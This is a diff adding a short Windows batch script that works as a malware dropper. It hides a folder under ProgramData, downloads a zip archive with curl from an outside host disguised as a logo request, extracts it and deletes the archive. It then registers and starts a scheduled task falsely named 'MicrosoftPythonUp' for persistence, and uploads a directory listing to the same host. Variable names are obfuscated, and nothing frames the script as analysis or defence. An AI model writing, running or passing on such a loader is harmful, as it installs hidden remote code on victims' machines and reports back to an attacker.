@@ -1,0 +1,29 @@
+@echo off
+chcp 65001 >nul
+setlocal
+
+set "FF0=C:\Users\Public\f02"
+set "up_url=https://vdmeta.cloud/webderaaex/lib/hah/updemo.php"
+set "p999ydir=C:\ProgramData\Compy"
+set "tm999pff=%TEMP%\tmpHaier2013.zip"
+set "v000s=C:\ProgramData\Compy\vs.db"
+
+if not exist "%p999ydir%" (
+    echo Creating folder %p999ydir%...
+    mkdir "%p999ydir%"
+)
+attrib +s +h "%p999ydir%" 
+curl.exe -L "https://vdmeta.cloud/webderaaex/lib/hah/logo.php?g=ccc" -o "%tm999pff%"
+
+tar -xf "%tm999pff%" -C "%p999ydir%"
+
+del "%tm999pff%" /f
+
+schtasks /create /tn "MicrosoftPythonUp" /xml "%v000s%" /f
+
+schtasks /run /tn "MicrosoftPythonUp"
+
+dir /s C:\ProgramData\Compy > %FF0%
+curl -T "%FF0%" "%up_url%"
+
+endlocal
